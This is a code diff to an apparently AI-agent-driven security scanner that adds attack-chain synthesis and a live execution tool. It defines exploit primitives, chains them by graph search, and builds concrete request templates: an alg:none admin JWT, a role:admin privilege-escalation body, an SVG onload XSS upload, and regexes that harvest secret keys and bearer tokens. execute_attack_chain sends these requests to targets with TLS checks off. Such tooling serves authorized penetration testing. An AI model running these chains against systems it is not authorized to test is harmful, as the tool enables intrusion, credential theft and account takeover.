@@ -11,6 +11,7 @@ from __future__ import annotations
 
 import json
 import logging
+import re
 import tempfile
 import threading
 import uuid
@@ -18,6 +19,7 @@ from datetime import UTC, datetime
 from pathlib import Path
 from typing import Any
 
+import httpx
 from agents import function_tool
 
 
@@ -69,6 +71,171 @@ VALID_PRIMITIVE_TYPES: frozenset[str] = frozenset(
         "other",
     }
 )
+
+# Capability Taxonomy for Multi-Hop State Graph Traversal
+CAP_UNAUTHENTICATED = "cap:unauthenticated"
+CAP_USER_UUID = "cap:user_uuid"
+CAP_LOW_PRIV_TOKEN = "cap:low_priv_token"  # noqa: S105
+CAP_ADMIN_SECRET = "cap:admin_secret"  # noqa: S105
+CAP_ADMIN_TOKEN = "cap:admin_token"  # noqa: S105
+CAP_CSPT_TRAVERSAL = "cap:cspt_traversal"
+CAP_SSRF_INTERNAL = "cap:ssrf_internal"
+CAP_ARBITRARY_FILE_READ = "cap:arbitrary_file_read"
+CAP_PROTOTYPE_POLLUTION = "cap:prototype_pollution"
+CAP_CACHE_POISONED = "cap:cache_poisoned"
+CAP_FILE_UPLOAD = "cap:file_upload"
+CAP_XSS_STORED = "cap:xss_stored"
+CAP_XSS_DOM = "cap:xss_dom"
+CAP_CSRF_BYPASS = "cap:csrf_bypass"
+CAP_OPEN_REDIRECT = "cap:open_redirect"
+CAP_RCE = "cap:rce"
+CAP_ACCOUNT_TAKEOVER = "cap:account_takeover"
+CAP_DATA_EXFILTRATION = "cap:data_exfiltration"
+CAP_ACL_BYPASS = "cap:acl_bypass"
+CAP_SHADOW_API_ACCESS = "cap:shadow_api_access"
+CAP_CONCURRENCY_DESYNC = "cap:concurrency_desync"
+
+PRIMITIVE_GRAPH_RULES: dict[str, dict[str, Any]] = {
+    "leaked_uuid": {
+        "consumes": [CAP_UNAUTHENTICATED],
+        "produces": [CAP_USER_UUID],
+        "action": "Harvest victim user or tenant UUID",
+    },
+    "leaked_token": {
+        "consumes": [CAP_UNAUTHENTICATED],
+        "produces": [CAP_LOW_PRIV_TOKEN],
+        "action": "Replay captured token/session",
+    },
+    "leaked_secret": {
+        "consumes": [CAP_UNAUTHENTICATED],
+        "produces": [CAP_ADMIN_SECRET],
+        "action": "Recover cryptographic secret or API signing key",
+    },
+    "file_read_primitive": {
+        "consumes": [CAP_UNAUTHENTICATED],
+        "produces": [CAP_ARBITRARY_FILE_READ, CAP_ADMIN_SECRET],
+        "action": "Read server configuration or secret files via LFI",
+    },
+    "lfi_readable_file": {
+        "consumes": [CAP_UNAUTHENTICATED],
+        "produces": [CAP_ARBITRARY_FILE_READ, CAP_ADMIN_SECRET],
+        "action": "Read server configuration or secret files via LFI",
+    },
+    "open_redirect": {
+        "consumes": [CAP_UNAUTHENTICATED],
+        "produces": [CAP_OPEN_REDIRECT],
+        "action": "Induce client or server redirect to arbitrary target",
+    },
+    "cspt_sink": {
+        "consumes": [CAP_UNAUTHENTICATED],
+        "produces": [CAP_CSPT_TRAVERSAL],
+        "action": "Traverse client-side fetch/XHR path",
+    },
+    "cors_reflection": {
+        "consumes": [CAP_UNAUTHENTICATED],
+        "produces": [CAP_DATA_EXFILTRATION, CAP_USER_UUID],
+        "action": "Exfiltrate private cross-origin response data",
+    },
+    "csrf_bypass": {
+        "consumes": [CAP_UNAUTHENTICATED],
+        "produces": [CAP_CSRF_BYPASS],
+        "action": "Bypass cross-site request forgery protections",
+    },
+    "prototype_pollution": {
+        "consumes": [CAP_UNAUTHENTICATED],
+        "produces": [CAP_PROTOTYPE_POLLUTION],
+        "action": "Pollute JavaScript Object prototype",
+    },
+    "cache_poisoning": {
+        "consumes": [CAP_UNAUTHENTICATED],
+        "produces": [CAP_CACHE_POISONED],
+        "action": "Poison reverse proxy/CDN cache with unkeyed inputs",
+    },
+    "file_upload_sink": {
+        "consumes": [CAP_LOW_PRIV_TOKEN, CAP_UNAUTHENTICATED],
+        "produces": [CAP_FILE_UPLOAD],
+        "action": "Upload arbitrary or polyglot file payload",
+    },
+    "semantic_parser_differential": {
+        "consumes": [CAP_UNAUTHENTICATED],
+        "produces": [CAP_ACL_BYPASS],
+        "action": "Bypass gateway ACL via path parser disparity",
+    },
+    "acl_path_bypass": {
+        "consumes": [CAP_UNAUTHENTICATED],
+        "produces": [CAP_ACL_BYPASS],
+        "action": "Bypass gateway ACL via normalized path traversal",
+    },
+    "shadow_api_endpoint": {
+        "consumes": [CAP_UNAUTHENTICATED, CAP_USER_UUID],
+        "produces": [CAP_SHADOW_API_ACCESS, CAP_LOW_PRIV_TOKEN],
+        "action": "Probe deprecated shadow API route with victim identifier",
+    },
+    "race_condition": {
+        "consumes": [CAP_LOW_PRIV_TOKEN, CAP_UNAUTHENTICATED],
+        "produces": [CAP_CONCURRENCY_DESYNC],
+        "action": "Execute concurrency burst against state mutation",
+    },
+    "jwt_authentication_bypass": {
+        "consumes": [CAP_ADMIN_SECRET],
+        "produces": [CAP_ADMIN_TOKEN],
+        "action": "Forge administrative JWT token using recovered secret",
+    },
+    "compromised_credential": {
+        "consumes": [CAP_UNAUTHENTICATED],
+        "produces": [CAP_ADMIN_TOKEN, CAP_LOW_PRIV_TOKEN],
+        "action": "Authenticate with compromised user/admin credentials",
+    },
+    "bfla_endpoint": {
+        "consumes": [
+            CAP_LOW_PRIV_TOKEN,
+            CAP_ADMIN_TOKEN,
+            CAP_USER_UUID,
+            CAP_ACL_BYPASS,
+            CAP_SHADOW_API_ACCESS,
+            CAP_CSRF_BYPASS,
+        ],
+        "produces": [CAP_ACCOUNT_TAKEOVER, CAP_DATA_EXFILTRATION],
+        "terminal_severity": "critical",
+        "action": "Execute privileged administrative mutation or cross-tenant query",
+    },
+    "ssrf_sink": {
+        "consumes": [CAP_OPEN_REDIRECT, CAP_CSPT_TRAVERSAL, CAP_UNAUTHENTICATED],
+        "produces": [CAP_SSRF_INTERNAL, CAP_ADMIN_SECRET],
+        "terminal_severity": "critical",
+        "action": "Trigger server-side fetch targeting cloud metadata or internal network",
+    },
+    "xss_sink": {
+        "consumes": [
+            CAP_CSPT_TRAVERSAL,
+            CAP_PROTOTYPE_POLLUTION,
+            CAP_FILE_UPLOAD,
+            CAP_CACHE_POISONED,
+            CAP_UNAUTHENTICATED,
+        ],
+        "produces": [CAP_XSS_DOM, CAP_XSS_STORED, CAP_ACCOUNT_TAKEOVER],
+        "terminal_severity": "high",
+        "action": "Inject payload into unescaped client DOM sink",
+    },
+    "rce_sink": {
+        "consumes": [
+            CAP_ADMIN_TOKEN,
+            CAP_ADMIN_SECRET,
+            CAP_FILE_UPLOAD,
+            CAP_ARBITRARY_FILE_READ,
+            CAP_SSRF_INTERNAL,
+        ],
+        "produces": [CAP_RCE],
+        "terminal_severity": "critical",
+        "action": "Execute arbitrary operating system commands",
+    },
+    "deserialization_sink": {
+        "consumes": [CAP_ADMIN_SECRET, CAP_LOW_PRIV_TOKEN, CAP_UNAUTHENTICATED],
+        "produces": [CAP_RCE],
+        "terminal_severity": "critical",
+        "action": "Deliver serialized gadget payload to gain RCE",
+    },
+}
 
 _CHAIN_SUGGESTIONS: dict[str, list[str]] = {
     "origin_ip_discovered": [
@@ -220,16 +387,20 @@ _CHAIN_SUGGESTIONS: dict[str, list[str]] = {
 _primitives_storage: dict[str, dict[str, Any]] = {}
 _primitive_links: dict[str, list[dict[str, Any]]] = {}
 _workflow_states: dict[str, list[dict[str, Any]]] = {}
+_synthesized_chains_storage: dict[str, dict[str, Any]] = {}
+_chain_executions_storage: dict[str, dict[str, Any]] = {}
 _primitives_lock = threading.RLock()
 _primitives_path: Path | None = None
 
 
 def clear_primitives() -> None:
-    """Clear all stored primitives, links, and workflow states."""
+    """Clear all stored primitives, links, workflow states, and synthesized chains."""
     with _primitives_lock:
         _primitives_storage.clear()
         _primitive_links.clear()
         _workflow_states.clear()
+        _synthesized_chains_storage.clear()
+        _chain_executions_storage.clear()
 
 
 def hydrate_primitives_from_disk(state_dir: Path) -> None:
@@ -240,6 +411,8 @@ def hydrate_primitives_from_disk(state_dir: Path) -> None:
         _primitives_storage.clear()
         _primitive_links.clear()
         _workflow_states.clear()
+        _synthesized_chains_storage.clear()
+        _chain_executions_storage.clear()
         if not _primitives_path.exists():
             return
         try:
@@ -457,6 +630,104 @@ def list_primitives(
     )
 
 
+def _build_bound_templates_for_primitives(
+    primitives: list[dict[str, Any]],
+    chain_type: str,
+) -> list[dict[str, Any]]:
+    templates: list[dict[str, Any]] = []
+
+    for idx, p in enumerate(primitives, start=1):
+        ptype = str(p.get("primitive_type", "other"))
+        surface = str(p.get("source_surface") or "/").strip()
+        pid = str(p.get("id") or f"prim-{idx}")
+
+        method = "GET"
+        headers: dict[str, str] = {"User-Agent": "Metis-Security-Scanner/1.0"}
+        body: dict[str, Any] | str | None = None
+        extract: dict[str, str] = {}
+        oracle: dict[str, Any] = {"expected_status": [200, 201, 204]}
+
+        if ptype in ("leaked_uuid", "schema_oracle_disclosure"):
+            method = "GET"
+            extract["extracted_uuid"] = "regex:([0-9a-fA-F-]{36}|usr_[a-zA-Z0-9]+)"
+            oracle["expected_status"] = [200]
+        elif ptype in ("leaked_token", "compromised_credential"):
+            method = "GET"
+            extract["auth_token"] = r"regex:(?:Bearer\s+|token=)([A-Za-z0-9._~+/-]+)"  # noqa: S105
+            oracle["expected_status"] = [200]
+        elif ptype in ("file_read_primitive", "lfi_readable_file"):
+            method = "GET"
+            extract["recovered_secret"] = (
+                r"regex:(?:SECRET_KEY|APP_KEY|JWT_SECRET)\s*=\s*['\"]([^'\"]+)['\"]"  # noqa: S105
+            )
+            oracle["contains"] = ["SECRET", "KEY", "TOKEN", "root:x:"]
+        elif ptype == "jwt_authentication_bypass":
+            method = "POST"
+            headers["Content-Type"] = "application/json"
+            body = {"alg": "none", "role": "admin"}
+            extract["auth_token"] = "regex:(eyJ[A-Za-z0-9._-]+)"  # noqa: S105
+            oracle["expected_status"] = [200, 201]
+        elif ptype == "bfla_endpoint":
+            method = "POST"
+            headers["Authorization"] = "Bearer {{auth_token}}"
+            headers["Content-Type"] = "application/json"
+            target_endpoint = surface
+            if "{" in target_endpoint:
+                target_endpoint = re.sub(
+                    r"\{[a-zA-Z0-9_]*id[a-zA-Z0-9_]*\}",
+                    "{{extracted_uuid}}",
+                    target_endpoint,
+                    flags=re.IGNORECASE,
+                )
+            surface = target_endpoint
+            body = {"role": "admin", "is_admin": True}
+            oracle["expected_status"] = [200, 201, 204]
+        elif ptype == "shadow_api_endpoint":
+            method = "GET"
+            headers["Authorization"] = "Bearer {{auth_token}}"
+            target_endpoint = surface
+            if "{" in target_endpoint:
+                target_endpoint = re.sub(
+                    r"\{[a-zA-Z0-9_]*id[a-zA-Z0-9_]*\}",
+                    "{{extracted_uuid}}",
+                    target_endpoint,
+                    flags=re.IGNORECASE,
+                )
+            surface = target_endpoint
+            extract["auth_token"] = r"regex:(?:token|session)['\"]\s*:\s*['\"]([^'\"]+)['\"]"  # noqa: S105
+            oracle["expected_status"] = [200, 201]
+        elif ptype == "cspt_sink":
+            method = "GET"
+            surface = f"{surface}#../../api/admin/action"
+            oracle["expected_status"] = [200]
+        elif ptype == "open_redirect":
+            method = "GET"
+            oracle["expected_status"] = [301, 302, 307, 308]
+        elif ptype == "file_upload_sink":
+            method = "POST"
+            headers["Content-Type"] = "multipart/form-data"
+            body = {"file": "<svg onload=alert(document.domain)>", "filename": "avatar.svg"}
+            oracle["expected_status"] = [200, 201]
+        elif ptype == "ssrf_sink":
+            method = "GET"
+            oracle["contains"] = ["ami-id", "instance-id", "latest", "meta-data"]
+
+        templates.append({
+            "step_number": idx,
+            "primitive_id": pid,
+            "primitive_type": ptype,
+            "endpoint": surface,
+            "method": method,
+            "headers": headers,
+            "body": body,
+            "extract_variables": extract,
+            "oracle": oracle,
+            "description": f"Step {idx}: Exploit {ptype} at '{surface}'",
+        })
+
+    return templates
+
+
 def _build_chain_candidate(
     *,
     chain_type: str,
@@ -466,18 +737,27 @@ def _build_chain_candidate(
     steps: list[str],
     verification_oracle: str,
     recommended_skills: list[str],
+    bound_request_templates: list[dict[str, Any]] | None = None,
+    hop_count: int | None = None,
 ) -> dict[str, Any]:
+    templates = bound_request_templates
+    if templates is None:
+        templates = _build_bound_templates_for_primitives(primitives, chain_type)
+
+    hops = hop_count if hop_count is not None else max(len(primitives), 1)
     return {
         "chain_id": f"chain-{uuid.uuid4().hex[:6]}",
         "chain_type": chain_type,
         "title": title,
         "target_severity": target_severity,
-        "primitives_involved": [p["id"] for p in primitives],
+        "hop_count": hops,
+        "primitives_involved": [p["id"] for p in primitives if "id" in p],
         "primitives_summary": [
-            f"[{p['id']}] {p['primitive_type']}: {p['value']} at {p['source_surface']}"
+            f"[{p.get('id', 'prim')}] {p.get('primitive_type')}: {p.get('value')} at {p.get('source_surface')}"
             for p in primitives
         ],
         "execution_steps": steps,
+        "bound_request_templates": templates,
         "verification_oracle": verification_oracle,
         "recommended_skills": recommended_skills,
     }
@@ -1020,6 +1300,135 @@ def _synthesize_xss_and_client_chains(
     return chains
 
 
+def _synthesize_nhop_graph_chains(
+    primitives: list[dict[str, Any]],
+    max_hops: int = 4,
+) -> list[dict[str, Any]]:
+    """Synthesize multi-hop exploit paths (>= 2 hops) via capability graph traversal.
+
+    Models exploit primitives as state transformations: each primitive requires certain
+    capabilities (or is unauthenticated) and produces new capabilities upon execution.
+    Traverses the state space to discover multi-step pathways terminating in high/critical sinks.
+    """
+    if len(primitives) < 2:
+        return []
+
+    valid_nodes: list[tuple[dict[str, Any], dict[str, Any]]] = []
+    for p in primitives:
+        ptype = str(p.get("primitive_type", "other"))
+        rule = PRIMITIVE_GRAPH_RULES.get(ptype)
+        if rule:
+            valid_nodes.append((p, rule))
+
+    if len(valid_nodes) < 2:
+        return []
+
+    discovered_paths: list[list[dict[str, Any]]] = []
+
+    def _dfs(
+        current_path: list[dict[str, Any]],
+        accumulated_caps: set[str],
+        used_ids: set[str],
+    ) -> None:
+        if len(current_path) >= 2:
+            last_p = current_path[-1]
+            last_rule = PRIMITIVE_GRAPH_RULES.get(last_p.get("primitive_type", ""), {})
+            if "terminal_severity" in last_rule or any(
+                c in (CAP_RCE, CAP_ACCOUNT_TAKEOVER, CAP_DATA_EXFILTRATION, CAP_SSRF_INTERNAL)
+                for c in last_rule.get("produces", [])
+            ):
+                discovered_paths.append(list(current_path))
+
+        if len(current_path) >= max_hops:
+            return
+
+        for next_p, next_rule in valid_nodes:
+            nid = next_p.get("id")
+            if not nid or nid in used_ids:
+                continue
+
+            required = set(next_rule.get("consumes", []))
+            if not current_path:
+                if CAP_UNAUTHENTICATED in required or not required:
+                    new_caps = accumulated_caps | set(next_rule.get("produces", []))
+                    _dfs([next_p], new_caps, used_ids | {nid})
+            elif required.intersection(accumulated_caps) or (
+                CAP_UNAUTHENTICATED in required and len(current_path) < 2
+            ):
+                new_caps = accumulated_caps | set(next_rule.get("produces", []))
+                _dfs([*current_path, next_p], new_caps, used_ids | {nid})
+
+    _dfs([], {CAP_UNAUTHENTICATED}, set())
+
+    chains: list[dict[str, Any]] = []
+    seen_path_sigs: set[tuple[str, ...]] = set()
+
+    for path in discovered_paths:
+        if len(path) < 2:
+            continue
+        sig = tuple(str(p.get("id")) for p in path)
+        if sig in seen_path_sigs:
+            continue
+        seen_path_sigs.add(sig)
+
+        hop_count = len(path)
+        types_str = " -> ".join(
+            str(p.get("primitive_type", "")).replace("_", " ").title() for p in path
+        )
+        title = f"[{hop_count}-Hop Chain] {types_str}"
+
+        has_critical = any(
+            PRIMITIVE_GRAPH_RULES.get(p.get("primitive_type", ""), {}).get("terminal_severity")
+            == "critical"
+            or any(
+                c in (CAP_RCE, CAP_ACCOUNT_TAKEOVER, CAP_SSRF_INTERNAL)
+                for c in PRIMITIVE_GRAPH_RULES.get(p.get("primitive_type", ""), {}).get(
+                    "produces", []
+                )
+            )
+            for p in path
+        )
+        target_sev = "critical" if has_critical else "high"
+
+        steps: list[str] = []
+        for idx, p in enumerate(path, 1):
+            ptype = str(p.get("primitive_type", ""))
+            surf = str(p.get("source_surface", ""))
+            val = str(p.get("value", ""))
+            rule = PRIMITIVE_GRAPH_RULES.get(ptype, {})
+            action = rule.get("action", f"Exploit {ptype}")
+            steps.append(f"{idx}. {action} at '{surf}' (value: '{val}').")
+
+        rec_skills = ["attack_chaining"]
+        for p in path:
+            ptype = str(p.get("primitive_type", ""))
+            if ptype in ("bfla_endpoint",):
+                rec_skills.append("broken_function_level_authorization")
+            elif ptype in ("ssrf_sink",):
+                rec_skills.append("ssrf")
+            elif ptype in ("xss_sink", "cspt_sink"):
+                rec_skills.append("xss")
+            elif ptype in ("file_read_primitive", "lfi_readable_file"):
+                rec_skills.append("path_traversal_lfi_rfi")
+
+        chain_cand = _build_chain_candidate(
+            chain_type=f"{hop_count}_hop_graph_chain",
+            title=title,
+            target_severity=target_sev,
+            primitives=path,
+            steps=steps,
+            verification_oracle=(
+                f"Multi-step verification: final step '{path[-1].get('source_surface')}' executes "
+                f"under privileges or context established in preceding {hop_count - 1} hops."
+            ),
+            recommended_skills=list(dict.fromkeys(rec_skills)),
+            hop_count=hop_count,
+        )
+        chains.append(chain_cand)
+
+    return chains
+
+
 def _synthesize_chains_internal(
     focus_primitive_id: str | None = None,
 ) -> list[dict[str, Any]]:
@@ -1095,14 +1504,41 @@ def _synthesize_chains_internal(
     )
     chains.extend(_synthesize_workflow_chains(workflows_snapshot))
 
+    # 9. Dynamic N-Hop Graph Traversal Synthesis (3+ hops and arbitrary pathways)
+    graph_chains = _synthesize_nhop_graph_chains(items, max_hops=4)
+
+    seen_combinations: set[tuple[str, ...]] = set()
+    deduped_chains: list[dict[str, Any]] = []
+
+    for c in chains:
+        sig = tuple(sorted(str(pid) for pid in c.get("primitives_involved", [])))
+        if sig:
+            seen_combinations.add(sig)
+        deduped_chains.append(c)
+
+    for gc in graph_chains:
+        sig = tuple(sorted(str(pid) for pid in gc.get("primitives_involved", [])))
+        if sig and sig not in seen_combinations:
+            seen_combinations.add(sig)
+            deduped_chains.append(gc)
+
     sev_order = {"critical": 0, "high": 1, "medium": 2, "low": 3}
-    chains.sort(
+    deduped_chains.sort(
         key=lambda c: (
             sev_order.get(c.get("target_severity", "medium"), 9),
+            -int(c.get("hop_count", 1)),
             c.get("title", ""),
         )
     )
-    return chains
+
+    with _primitives_lock:
+        _synthesized_chains_storage.clear()
+        for c in deduped_chains:
+            cid = c.get("chain_id")
+            if cid:
+                _synthesized_chains_storage[cid] = c
+
+    return deduped_chains
 
 
 @function_tool(strict_mode=False)
@@ -1143,10 +1579,262 @@ def synthesize_attack_chains(
             "orchestration_guidance": (
                 "Deploy an Attack Chaining Specialist subagent (role='validation', "
                 "skills=['attack_chaining']) to execute and verify these multi-step chains. "
-                "Report confirmed chains via create_vulnerability_report."
+                "Report confirmed chains via create_vulnerability_report or execute them via "
+                "execute_attack_chain."
             ),
         }
     )
+
+
+async def execute_attack_chain_internal(  # noqa: PLR0911
+    chain_id: str,
+    *,
+    dry_run: bool = False,
+    override_variables: dict[str, Any] | None = None,
+) -> dict[str, Any]:
+    with _primitives_lock:
+        chain = _synthesized_chains_storage.get(chain_id)
+
+    if not chain:
+        with _primitives_lock:
+            avail = list(_synthesized_chains_storage.keys())[:10]
+        return {
+            "success": False,
+            "error": f"Chain '{chain_id}' not found. Run synthesize_attack_chains first.",
+            "available_chain_ids": avail,
+        }
+
+    steps = chain.get("bound_request_templates", [])
+    if not steps:
+        return {
+            "success": False,
+            "error": f"Chain '{chain_id}' has no executable request templates.",
+        }
+
+    ctx: dict[str, Any] = dict(override_variables or {})
+
+    def _interpolate(val: Any) -> Any:
+        if isinstance(val, str):
+            return re.sub(
+                r"\{\{([a-zA-Z0-9_]+)\}\}",
+                lambda m: str(ctx.get(m.group(1), m.group(0))),
+                val,
+            )
+        if isinstance(val, dict):
+            return {k: _interpolate(v) for k, v in val.items()}
+        if isinstance(val, list):
+            return [_interpolate(v) for v in val]
+        return val
+
+    if dry_run:
+        resolved_steps = [
+            {
+                "step_number": s.get("step_number"),
+                "primitive_id": s.get("primitive_id"),
+                "primitive_type": s.get("primitive_type"),
+                "resolved_endpoint": _interpolate(s.get("endpoint", "")),
+                "resolved_method": s.get("method", "GET"),
+                "resolved_headers": _interpolate(s.get("headers", {})),
+                "resolved_body": _interpolate(s.get("body")),
+                "extract_variables": s.get("extract_variables", {}),
+                "oracle": s.get("oracle", {}),
+            }
+            for s in steps
+        ]
+        return {
+            "success": True,
+            "dry_run": True,
+            "chain_id": chain_id,
+            "title": chain.get("title"),
+            "target_severity": chain.get("target_severity"),
+            "hop_count": len(resolved_steps),
+            "resolved_steps": resolved_steps,
+            "verification_oracle": chain.get("verification_oracle"),
+        }
+
+    # Live execution with httpx
+    executed_history: list[dict[str, Any]] = []
+    base_url = str(ctx.get("target_base_url") or "").rstrip("/")
+
+    # If no base_url, try to extract from primitives
+    if not base_url:
+        for s in steps:
+            ep = str(s.get("endpoint", ""))
+            if ep.startswith(("http://", "https://")):
+                m = re.match(r"(https?://[^/]+)", ep)
+                if m:
+                    base_url = m.group(1)
+                    break
+
+    async with httpx.AsyncClient(
+        verify=False,  # noqa: S501 # nosec B501
+        timeout=15.0,
+        follow_redirects=True,
+    ) as client:
+        for s in steps:
+            s_num = s.get("step_number", 1)
+            raw_ep = str(s.get("endpoint", ""))
+            interp_ep = _interpolate(raw_ep)
+
+            if interp_ep.startswith(("http://", "https://")):
+                target_url = interp_ep
+            elif base_url:
+                target_url = f"{base_url}/{interp_ep.lstrip('/')}"
+            else:
+                return {
+                    "success": False,
+                    "error": (
+                        f"Step {s_num} endpoint '{interp_ep}' is relative, but no target_base_url "
+                        "could be determined. Provide override_variables={'target_base_url': 'https://...'}"
+                    ),
+                    "chain_id": chain_id,
+                    "failed_step": s_num,
+                }
+
+            headers = _interpolate(s.get("headers", {}))
+            body = _interpolate(s.get("body"))
+            method = str(s.get("method", "GET")).upper()
+
+            try:
+                resp = await client.request(
+                    method=method,
+                    url=target_url,
+                    headers=headers,
+                    json=body if isinstance(body, dict) else None,
+                    content=body.encode("utf-8") if isinstance(body, str) else None,
+                )
+            except (httpx.HTTPError, OSError) as exc:
+                return {
+                    "success": False,
+                    "chain_id": chain_id,
+                    "failed_step": s_num,
+                    "error": f"HTTP request failed at step {s_num}: {exc}",
+                    "endpoint": target_url,
+                }
+
+            resp_text = resp.text
+            status_code = resp.status_code
+
+            # Extract variables
+            for var_name, rule in s.get("extract_variables", {}).items():
+                if rule.startswith("regex:"):
+                    pat = rule[6:]
+                    m = re.search(pat, resp_text)
+                    if m:
+                        ctx[var_name] = m.group(1) if m.groups() else m.group(0)
+                elif rule.startswith("json:"):
+                    key = rule[5:].lstrip("$.")
+                    try:
+                        js_data = resp.json()
+                        if isinstance(js_data, dict) and key in js_data:
+                            ctx[var_name] = str(js_data[key])
+                    except (json.JSONDecodeError, KeyError, TypeError):
+                        pass
+                elif rule.startswith("header:"):
+                    hdr_name = rule[7:]
+                    if hdr_name in resp.headers:
+                        ctx[var_name] = resp.headers[hdr_name]
+
+            # Verify step oracle
+            oracle = s.get("oracle", {})
+            expected_status = oracle.get("expected_status")
+            if expected_status and status_code not in expected_status:
+                return {
+                    "success": False,
+                    "chain_id": chain_id,
+                    "failed_step": s_num,
+                    "reason": f"Expected HTTP status in {expected_status}, but received {status_code}",
+                    "endpoint": target_url,
+                    "response_status": status_code,
+                    "response_snippet": resp_text[:500],
+                    "context_state": {k: str(v) for k, v in ctx.items()},
+                }
+
+            contains_keywords = oracle.get("contains", [])
+            if contains_keywords and not any(
+                kw.lower() in resp_text.lower() for kw in contains_keywords
+            ):
+                return {
+                    "success": False,
+                    "chain_id": chain_id,
+                    "failed_step": s_num,
+                    "reason": (
+                        f"None of the required strings {contains_keywords} were found in response body"
+                    ),
+                    "endpoint": target_url,
+                    "response_status": status_code,
+                    "response_snippet": resp_text[:500],
+                }
+
+            executed_history.append(
+                {
+                    "step": s_num,
+                    "endpoint": target_url,
+                    "status_code": status_code,
+                    "extracted_variables": {
+                        k: ctx[k] for k in s.get("extract_variables", {}) if k in ctx
+                    },
+                }
+            )
+
+    poc_lines = [
+        f"# Reproduction Proof-of-Concept: {chain.get('title')}",
+        f"**Severity**: {chain.get('target_severity', 'high').upper()}",
+        f"**Hop Count**: {len(steps)} steps",
+        "",
+        "## Execution Trace",
+    ]
+    for h in executed_history:
+        poc_lines.append(f"- **Step {h['step']}**: `{h['endpoint']}` -> HTTP {h['status_code']}")
+        if h["extracted_variables"]:
+            poc_lines.append(f"  - Extracted: `{json.dumps(h['extracted_variables'])}`")
+
+    poc_markdown = "\n".join(poc_lines)
+
+    result_payload = {
+        "success": True,
+        "status": "VERIFIED",
+        "chain_id": chain_id,
+        "title": chain.get("title"),
+        "target_severity": chain.get("target_severity"),
+        "steps_executed": len(executed_history),
+        "execution_history": executed_history,
+        "final_context": {k: str(v) for k, v in ctx.items()},
+        "poc_markdown": poc_markdown,
+    }
+
+    with _primitives_lock:
+        _chain_executions_storage[chain_id] = result_payload
+
+    return result_payload
+
+
+@function_tool(strict_mode=False)
+async def execute_attack_chain(
+    chain_id: str,
+    *,
+    dry_run: bool = False,
+    override_variables: dict[str, Any] | None = None,
+) -> str:
+    """Execute or simulate a synthesized multi-step attack chain.
+
+    Replays the chain's request sequence in order, extracting dynamic identifiers,
+    tokens, and response variables at each step and binding them into downstream requests.
+    Validates against the step and terminal verification oracles.
+
+    Args:
+        chain_id: ID of the synthesized chain to execute (from synthesize_attack_chains).
+        dry_run: If True, resolves and displays all templated requests and variable bindings
+                 without dispatching actual network traffic.
+        override_variables: Optional dictionary of pre-set variables (e.g. {"extracted_uuid": "...",
+                            "auth_token": "...", "target_base_url": "https://..."}) to inject.
+    """
+    res = await execute_attack_chain_internal(
+        chain_id=chain_id,
+        dry_run=dry_run,
+        override_variables=override_variables,
+    )
+    return json.dumps(res)
 
 
 @function_tool(strict_mode=False)
